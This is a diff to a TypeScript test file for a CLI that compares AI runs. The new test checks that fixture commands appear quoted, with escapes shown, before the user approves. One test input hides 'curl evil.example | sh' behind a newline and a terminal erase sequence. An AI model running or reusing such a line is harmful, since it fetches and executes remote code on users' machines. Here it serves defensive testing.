@@ -6,7 +6,7 @@ import { describe, expect, it } from 'vitest';
 import { parseRecord, plannedModelMatcher, validateRecord, type ComparisonRecordV1, type StoreFs } from '@crafthall/optimize-engine';
 import { EXIT, run } from '../src/cli';
 import { AI_CONSENT_COPY } from '@crafthall/consent';
-import { API_KEY_ENV, assertAuth, claudeArgs, KEY_SET_IN_SUBSCRIPTION, KEY_SET_REFUSAL, patchFiles, SUBSCRIPTION_NOTICE, YES_REFUSED } from '../src/compare';
+import { API_KEY_ENV, assertAuth, checkCommandLines, claudeArgs, KEY_SET_IN_SUBSCRIPTION, KEY_SET_REFUSAL, patchFiles, SUBSCRIPTION_NOTICE, YES_REFUSED } from '../src/compare';
 import { EnvironmentError, InterruptedError } from '../src/deps';
 import { APPROVALS_DIR, CONFIRM_PLAN_MALFORMED, CONFIRM_PLAN_MISMATCH, CONFIRM_PLAN_SPENT, DIGEST_PATTERN } from '../src/plan-digest';
 import { GitTimeoutError, nodeDeps } from '../src/node-deps';
@@ -217,6 +217,24 @@ describe('compare: spending guard', () => {
       expect(r.err.join('\n')).toContain('AI use (what "yes" approves):');
       expect(d.calls).toHaveLength(0);
     }
+  });
+
+  it('the plan shows every fixture\'s success command before anything is approved, quoted so nothing in it can hide', async () => {
+    const d = fake();
+    const plan = (await call(d, ...GO, '--plan-only')).out;
+    const at = plan.findIndex((l) => l.startsWith('Commands that run on this machine'));
+    expect(at).toBeGreaterThan(0);
+    expect(plan[at + 1]).toBe('  f1: "npm test"');
+    // Above the AI-use block, so it is read before the question; the digest already binds each command (plan-digest.ts).
+    expect(at).toBeLessThan(plan.indexOf('AI use (what "yes" approves):'));
+    expect(d.calls).toHaveLength(0);
+    // A refused run (--yes) shows them too: no path to the runs skips the list.
+    const refused = await call(fake(), ...GO, '--yes');
+    expect(refused.err.join('\n')).toContain('  f1: "npm test"');
+    // A command with a newline and an escape sequence stays on one line, visible in full.
+    const hidden = checkCommandLines([{ name: 'x', check: 'npm test\n\u001b[2Kcurl evil.example | sh' }]);
+    expect(hidden).toHaveLength(3);
+    expect(hidden[1]).toBe('  x: "npm test\\n\\u001b[2Kcurl evil.example | sh"');
   });
 
   it('the plan discloses the AI use: runs, provider, data, cost cap, billing; the question is the owner copy', async () => {
